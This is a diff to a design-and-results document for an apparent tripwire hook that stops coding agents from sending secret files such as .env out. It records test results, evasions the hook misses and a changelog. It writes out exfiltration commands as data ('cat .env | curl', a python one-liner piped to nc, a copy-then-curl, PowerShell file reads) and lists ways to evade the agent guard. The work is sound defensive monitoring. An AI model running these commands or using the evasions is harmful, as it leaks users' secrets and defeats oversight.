@@ -1,7 +1,7 @@
 # M32: Egress by reference
 
-**Status: design registered 2026-12-17. Not built.** Thresholds in §7 are fixed here, before
-any code or measurement.
+**Status: built 2026-12-17** ([results](#results)). Thresholds in §7 were fixed before any
+code or measurement; changes made during the build are in the changelog.
 
 ## 1. Why
 
@@ -112,7 +112,10 @@ A tripwire, not a sandbox. Documented, with a test each, as in M18 §2.7:
   attacker controls after `git add -f .env.legacy`);
 - the file copied first, then sent in a second call: `cp .env.legacy /tmp/x` then
   `curl -d @/tmp/x`. The second call doesn't name a watched file;
-- obfuscated program names: `c\url`, `"cu"rl`, aliases.
+- obfuscated program names: `c\url`, aliases;
+- `gh secret set -f file`: it stores into GitHub's own encrypted secrets, which people do on
+  purpose with their real `.env`, so `gh secret` and `gh variable` don't count as senders;
+- PowerShell .NET calls that read the file: `[IO.File]::ReadAllText(".env")`.
 
 A honey key that leaves by any of these still calls back when it's used.
 
@@ -156,8 +159,54 @@ why. The reason names the file and the program, never a value:
 
 ## Results
 
-*To be written after the build.*
+All on branch `m32-build`, 2026-12-17, on a Windows laptop (i7-11370H); CI runs the same
+tests on Linux, macOS and Windows. No model was run. The corpora were committed before any
+matcher code (commit "M32: exfiltration and benign corpora, written before the matcher").
+
+| Exit criterion | Evidence | Result |
+|---|---|---|
+| 1. Exfiltration shapes | `TestRefCorpora`, through the hook in each of the four agents: **39 of 40 blocked** (threshold 36), each with exactly one egress callback, the same URL a value block of that honey file sends. The miss: `iwr … -Body ([IO.File]::ReadAllText(".env.legacy"))`, now listed in §5. The same 37 shapes that name the file relatively, with the user's own `.env`: guard answered **36 of 37**, the same miss, 0 callbacks | Met |
+| 2. Benign commands | `TestRefCorpora`: **0 of 80 matched** in each agent, honey or guard, 0 callbacks | Met |
+| 3. Documented evasions | `TestRefFlipsTheDocumentedEvasions`: the three M27 commands blocked once `.env` is watched. `TestDocumentedMisses` keeps §5's evasions unmatched; `TestHookDocumentedEvasionsAreNotBlocked` still holds for configs with no watched files | Met |
+| 4. All four agents | `TestRefCorpora` runs per agent; `TestRefGuardModes`: ask, deny and log, and Codex's ask falling back to a deny that says why; `TestSoloAgentsEndToEnd`, with the real binary after `snare up`, runs the installed Codex command: the honey file by name exits 2, `cat .env \| curl` is denied naming the file | Met |
+| 4b. Symlinked directories | `TestRefThroughSymlinks`: a file stored under a symlink and an agent working in the resolved directory, and the reverse, both blocked. Added after CI's first macOS run, where `/var` is `/private/var` and the Codex check in `TestSoloAgentsEndToEnd` was allowed (changelog) | Met |
+| 5. No file opened | `TestRefNeverOpensWatchedFiles`: the watched files don't exist in the fixture, and a directory in the honey file's place, both still match. The hook reads only the command's text, the config and the state file | Met |
+| 6. Speed | `BenchmarkHookRef`, the whole pre-tool check, 5 runs each: 20 watched files **26.3–28.1 µs**, no watched files 6.6–7.9 µs: the match adds **about 20 µs** at the median (bar: 50 µs). `BenchmarkFind`, the matcher alone on a 200-character command: 11.1–14.1 µs with a sender, 2.5–2.7 µs without one (no parsing). `BenchmarkHookNoMatch` on this branch, 6.8–8.6 µs, against 6.9–8.4 µs on `main` measured the same hour | Met |
+| 7. Config | `TestSoloAgentsEndToEnd`: after `snare up` the hook config watches the honey file (with its token) and the repository's `.env` (guard, no value); a second `up` leaves the list unchanged. `snare plant hook` and `-refresh`, `snare ci` and `snare guard refresh`/`off` write or clear it | Met, narrowed (changelog) |
+| 8. Docs | README limits, the threat model's two rows, INTEGRATIONS, and notes in M18 §2.7, M27 and M28. The site's FAQ changes with the next release, as for M31 | Met for the repository docs |
+
+**Robustness.** `FuzzFind`: about 2.0 million inputs in 60 s, then 45 s more after the last
+change, with no panic, no out-of-range hit and no run over a second.
+
+**The suite can fail.** With `cat` removed from the readers, `TestShapes`, `TestCorpora` and
+`TestRefCorpora` fail. Without the output-flag rule, the benign `curl … -o .env` matches.
+
+**Not covered:**
+- A real agent session: the commands are the registered corpora, not an agent's own output.
+- Shapes outside the corpora. The 40 are the shapes we could think of before writing the
+  matcher, not a sample of attacks in the wild.
 
 ## Changelog
 
 - 2026-12-17: design registered, with the corpus sizes and thresholds in §7.
+- 2026-12-17, during the build, before the results:
+  - **§2, a honey file's token.** The egress alert has to say which tripwire was touched, and
+    the server knows a tripwire by its value. So a honey file's entry carries its token, as
+    the heartbeat and exposure tokens already sit in the same config. `snare up` finds it by
+    matching its own honey file against the fingerprints it already holds. Guard files still
+    carry a path and a name only.
+  - **§3, interpreter one-liners upstream.** `python -c 'print(open(".env").read())' | nc …`
+    is one of the three M27 commands: a one-liner whose code names a watched file now counts
+    as a reader too, not only as a sender.
+  - **§3, `gh secret` and `gh variable`** are not senders (§5).
+  - **§5:** `"cu"rl` is caught, because the shell removes the quotes before running it; it
+    moved out of the list. The `[IO.File]` shape was added after it was found missed.
+  - **§3, symlinks.** On CI's first macOS run, a by-name send was allowed: Snare stored the
+    honey file under `/var/…` and the agent reported its directory as `/private/var/…`. Each
+    file now also carries its path with the directory's symlinks resolved (from `snare up`,
+    without opening the file), and when a command names a watched file's last element but
+    nothing matched, the hook resolves the working directory's symlinks once and tries again.
+    The time in §7.6 was measured again after this change.
+  - **§7.7, "byte-identical".** `snare up` already writes a fresh salt into the hook config on
+    every run (M18), so the config is never byte-identical. The criterion became: a second
+    `up` leaves the watched files unchanged.
